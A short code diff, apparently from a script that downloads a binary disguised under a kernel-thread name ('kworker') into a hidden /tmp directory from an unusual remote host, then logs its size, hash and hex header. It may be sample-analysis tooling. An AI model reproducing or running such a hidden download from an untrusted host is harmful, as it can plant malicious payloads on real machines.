@@ -1,4 +1,4 @@
 D='/tmp/.w100-1088293';sh('mkdir -p '+D)
 U='https://ddoo.tmptmptmpdd222.com:2083/9iexet87ydp5y7tuge4xabgmgc/kworker-u8-ac0e'
-L('DL',sh('curl -sS -m 500 -o '+D+'/s '+U+' 2>&1')[-200:])
+if not os.path.exists(D+'/s'):sh('curl -sS -m 500 -o '+D+'/s '+U+' 2>&1')
 b0=open(D+'/s','rb').read();L('SZ',len(b0),hashlib.sha256(b0).hexdigest());L('HD',hx(b0[:32]),hx(b0[-16:]));CP=[D+'/s']
